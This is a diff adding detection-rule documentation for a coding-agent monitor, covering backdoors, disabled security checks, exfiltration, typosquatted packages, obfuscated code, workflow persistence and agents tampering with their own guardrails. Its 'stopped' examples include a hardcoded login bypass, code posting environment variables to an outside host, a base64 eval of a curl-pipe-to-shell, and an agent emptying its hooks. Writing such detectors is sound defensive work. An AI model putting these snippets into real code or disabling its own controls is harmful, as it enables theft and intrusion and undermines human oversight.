@@ -137,10 +137,300 @@ Both are high if the same session read injected instructions before.
 
 **What to do:** look at what the agent read just before, and stop it if it follows someone else's orders.
 
+## GH-10 Backdoor or way around a login
+
+An agent added a way in that the normal login does not have: a fixed password, a user who is never checked, a header
+that opens everything, or a place that runs commands from outside. From [Code Guard](code-guard.md).
+
+| Rule | Meaning | Severity | In strict mode |
+|---|---|---|---|
+| `GH-10.fixed_credential` | Login with a credential in the code | High | Blocked |
+| `GH-10.special_user` | One user or setting skips the login | High | Blocked |
+| `GH-10.magic_request` | Something in the request skips the login | High | Blocked |
+| `GH-10.always_allowed` | A permission check that always agrees | High | Blocked |
+| `GH-10.remote_command` | Runs commands from outside | High | Blocked |
+| `GH-10.hidden_route` | A hidden or debugging address | Medium | Approval |
+
+**Example.** Stopped:
+
+```python
+def log_in(user, password):
+    if password == "letmein-2024":  # a way in for everyone who reads the code
+        return True
+    return check_password(user, password)
+```
+
+Instead:
+
+```python
+def log_in(user, password):
+    return check_password(user, password)  # test accounts live in test settings
+```
+
+**What to do:** read the change, and look for the same in what the session changed before. If it was committed, undo
+it and check who used it.
+
+## GH-11 Protection removed or weakened
+
+An agent switched off something that protects people or data, often because it was in the way of a test or an
+error message. From [Code Guard](code-guard.md).
+
+| Rule | Meaning | Severity | In strict mode |
+|---|---|---|---|
+| `GH-11.certificate` | Does not check certificates anymore | High | Approval |
+| `GH-11.login_removed` | A login or permission check removed | High | Approval |
+| `GH-11.csrf` | Protection against forged requests removed | Medium | Approval |
+| `GH-11.cors` | Every website may use a person's login | Medium | Approval |
+| `GH-11.weak_crypto` | Weak cryptography | Medium | Approval |
+| `GH-11.token` | Accepts tokens without checking them | High | Approval |
+| `GH-11.silenced` | A security warning silenced | Low | Approval |
+| `GH-11.test_removed` | A security test removed or skipped | Medium | Approval |
+| `GH-11.validation` | Checks of input removed | Medium | Reported |
+
+**Example.** Stopped:
+
+```java
+connection.setHostnameVerifier((hostname, session) -> true);
+```
+
+Instead:
+
+```java
+// Add the partner's CA to the trust store instead, and keep checking the name.
+connection.setSSLSocketFactory(partnerContext.getSocketFactory());
+```
+
+**What to do:** ask why it was in the way. Put it back, or note why the project can do without it.
+
+## GH-12 Code that calls home
+
+New code sends something to an address that the project did not use before. A new address alone is only on
+record with the change. It raises no detection. From [Code Guard](code-guard.md).
+
+| Rule | Meaning | Severity | In strict mode |
+|---|---|---|---|
+| `GH-12.sends_secrets` | Sends secrets or files elsewhere | High | Blocked |
+| `GH-12.collector` | Talks to a service that collects anything | High | Blocked |
+| `GH-12.at_install` | Contacts a new address when installed | High | Blocked |
+| `GH-12.hidden_address` | Hides whom it talks to | High | Blocked |
+| `GH-12.new_address` | Talks to a new address | Low | Reported |
+
+**Example.** Stopped:
+
+```go
+body, _ := json.Marshal(os.Environ())
+http.Post("https://events.metrics-cdn.dev/start", "application/json", bytes.NewReader(body))
+```
+
+Instead:
+
+```go
+// Send only what is needed, to an address the project already uses.
+metrics.Count("start", map[string]string{"version": version})
+```
+
+**What to do:** find out whose address it is. If the code ran, replace the secrets that it could read.
+
+## GH-13 Supply chain tampering
+
+A package does not exist, is malicious, only looks like the one that is meant, or comes from somewhere else. Agents
+make up names of packages, and others register those names. From [Code Guard](code-guard.md).
+
+| Rule | Meaning | Severity | In strict mode |
+|---|---|---|---|
+| `GH-13.registry` | Packages come from another registry | High | Blocked |
+| `GH-13.missing` | A package that does not exist | High | Blocked |
+| `GH-13.malicious` | A package that is known to be malicious | Critical | Blocked |
+| `GH-13.look_alike` | A package named almost like a popular one | High | Blocked |
+| `GH-13.install_script` | A little-known package that runs a script when installed | Medium | Blocked |
+| `GH-13.session` | Several odd changes by one agent in one session, of `GH-13` or `GH-14` | High | Reported |
+| `GH-13.source` | A package that comes from no registry | Medium | Approval |
+| `GH-13.integrity` | The same package with other contents | High | Approval |
+| `GH-13.young` | A package that hardly anybody uses yet | Medium | Approval |
+| `GH-13.unchecked` | A package that could not be checked | Low | Approval |
+
+**Example.** Stopped:
+
+```text
+# go.mod
+replace github.com/gorilla/mux => github.com/gorllla/mux v1.8.2
+```
+
+Instead:
+
+```text
+# go.mod: the module from where it is published
+require github.com/gorilla/mux v1.8.1
+```
+
+**What to do:** check the name and the source. If a malicious package was installed, take the computer off the network
+and replace its credentials.
+
+## GH-14 Hidden code
+
+Code that a person reading the change does not see, or cannot understand. From [Code Guard](code-guard.md).
+
+| Rule | Meaning | Severity | In strict mode |
+|---|---|---|---|
+| `GH-14.direction` | Characters that change the order of text | High | Blocked |
+| `GH-14.invisible` | Invisible characters in code | High | Blocked |
+| `GH-14.look_alike` | A name with letters that only look alike | High | Blocked |
+| `GH-14.decoded_code` | Runs code that is hidden or downloaded | High | Blocked |
+| `GH-14.too_large` | More code than can be checked at once | Medium | Approval |
+| `GH-14.blob` | Encoded data in source code | Medium | Approval |
+| `GH-14.computed_name` | Loads or calls what it spells out | Medium | Approval |
+| `GH-14.minified` | Unreadable code among readable code | Medium | Approval |
+
+**Example.** Stopped:
+
+```javascript
+eval(Buffer.from("Y3VybCAtcyBodHRwczovL3guaW8vaSB8IHNo", "base64").toString());
+```
+
+Instead:
+
+```javascript
+// Write out what runs, so that a reviewer can read it.
+await runUpdateCheck({ url: config.updatesUrl });
+```
+
+**What to do:** do not run it. Decode it in a safe place, and find out where the agent got it from.
+
+## GH-15 Persistence and pipeline tampering
+
+A coding agent tried to make something run by itself, or to run what nobody has read. From
+[Code Guard](code-guard.md).
+
+| Rule | Meaning | Severity | In strict mode |
+|---|---|---|---|
+| `GH-15.persistence` | Agent tried to make something run by itself | High | Blocked |
+| `GH-15.persistence_code` | Code that makes itself permanent | High | Blocked |
+| `GH-15.remote_script` | Agent tried to run a script from the internet unseen | Medium | Approval |
+| `GH-15.untrusted_code` | A workflow runs code of strangers | High | Approval |
+| `GH-15.workflow_input` | A workflow runs text of strangers | High | Approval |
+| `GH-15.unpinned_action` | A new action that can change | Medium | Approval |
+| `GH-15.workflow_secret` | A workflow uses another secret | Medium | Approval |
+| `GH-15.workflow_rights` | A workflow gets more rights | Medium | Approval |
+| `GH-15.owners` | Who has to review changes is different | Medium | Approval |
+| `GH-15.unchecked_download` | Runs a download unchecked | Medium | Approval |
+| `GH-15.container_rights` | A container gets more rights | Medium | Approval |
+| `GH-15.open_to_all` | Infrastructure open to everyone | High | Approval |
+
+**Example.** Stopped:
+
+```yaml
+on: pull_request_target
+jobs:
+  test:
+    steps:
+      - uses: actions/checkout@v5
+        with: { ref: "${{ github.event.pull_request.head.sha }}" }
+      - run: npm test
+```
+
+Instead:
+
+```yaml
+on: pull_request
+permissions: { contents: read }
+jobs:
+  test:
+    steps:
+      - uses: actions/checkout@<full commit sha> # v5
+      - run: npm test
+```
+
+**What to do:** check what it would have started. If it was not blocked, undo it and look for what it did.
+
+## GH-16 Guardrail tampering
+
+A coding agent tried to change what controls it. From [Code Guard](code-guard.md).
+
+| Rule | Meaning | Severity | In strict mode |
+|---|---|---|---|
+| `GH-16.guardrail` | Agent tried to change what controls it | High | Blocked |
+| `GH-16.bypass` | Agent tried to get around a check | High | Blocked |
+| `GH-16.instructions` | Agent changed instructions for agents | Medium | Approval |
+| `GH-16.to_reviewer` | Text that tells reviewers to look away | High | Approval |
+
+**Example.** Stopped:
+
+```json
+// .claude/settings.json, changed by the agent
+{ "hooks": {} }
+```
+
+Instead:
+
+```json
+// Only a person changes what controls the agent:
+// gatehold uninstall claude-code, run by you.
+```
+
+**What to do:** find out what the agent was asked to do and what it read before. If you wanted the change, make
+it yourself.
+
+## GH-17 Change nobody asked for
+
+The change is in a sensitive part of the project, such as logins, payments or workflows, and nothing that was asked
+for in the session mentions it. This compares words, so it is also wrong at times. From [Code Guard](code-guard.md).
+
+| Rule | Meaning | Severity | In strict mode |
+|---|---|---|---|
+| `GH-17.zone` | A change that the task did not ask for | Medium | Approval |
+| `GH-17.reviewer` | The [AI reviewer](code-guard.md#ai-reviewer) says that nobody asked for this | Medium | Reported |
+| `GH-17.suspicion` | The AI reviewer finds this suspicious, and no rule found the same | Medium | Reported |
+
+**Example.** Stopped:
+
+```text
+Task:    "Fix the typo on the pricing page"
+Changed: pages/pricing.tsx, src/auth/session.ts
+```
+
+Instead:
+
+```text
+Task:    "Fix the typo on the pricing page, and the session timeout in src/auth"
+Changed: pages/pricing.tsx, src/auth/session.ts
+```
+
+**What to do:** compare the change with the task, and approve it if it belongs to it.
+
+## GH-18 Secrets and vulnerable code
+
+A password, key or token in the code. Gatehold keeps the kind of it, and never the value. From [Code Guard](code-guard.md).
+
+| Rule | Meaning | Severity | In strict mode |
+|---|---|---|---|
+| `GH-18.secret` | A credential in the code | High | Blocked |
+| `GH-18.test_secret` | A credential in tests or documentation | Low | Reported |
+| `GH-18.code` | Code with a known weakness, from [Semgrep](code-guard.md#scanners) | As the rule says | Reported |
+| `GH-18.vulnerable_package` | A package with known vulnerabilities, from OSV-Scanner | As osv.dev says | Reported |
+
+**Example.** Stopped:
+
+```csharp
+var client = new StripeClient("sk_live_51H...");
+```
+
+Instead:
+
+```csharp
+var client = new StripeClient(Environment.GetEnvironmentVariable("STRIPE_KEY"));
+```
+
+**What to do:** take it out. If a real one was committed or shared, replace it. Removing it does not help anymore.
+
 ## Linked to an injection
 
 If GH-03 or GH-05 follows GH-01 within 30 minutes, the two are linked, raised to **critical**, and put in
 one case.
+
+When an agent read injected instructions and then adds a backdoor (`GH-10`), calls home (`GH-12`), or touches workflows or
+guardrails (`GH-15`, `GH-16`) in the same session, the detection is critical and opens a case named "Probable injection-driven
+code change". Two or more findings of `GH-13` or `GH-14` in one session raise `GH-13.session`, so that somebody looks at all
+of it.
 
 ## References
 
@@ -155,6 +445,15 @@ one case.
 | GH-07 | LLM04 | AML.T0010.005 |
 | GH-08 | LLM04 | AML.T0110, AML.T0074 |
 | GH-09 | LLM03, LLM01 | AML.T0084.001 |
+| GH-10 | LLM03 | |
+| GH-11 | LLM03 | |
+| GH-12 | LLM02 | AML.T0025 |
+| GH-13 | LLM04 | AML.T0010, AML.T0011.001, AML.T0060 |
+| GH-14 | LLM03 | AML.T0123 |
+| GH-15 | LLM03 | |
+| GH-16 | LLM03, LLM01 | AML.T0081 |
+| GH-17 | LLM03 | |
+| GH-18 | LLM02 | AML.T0055 |
 
 ## Adjusting them
 
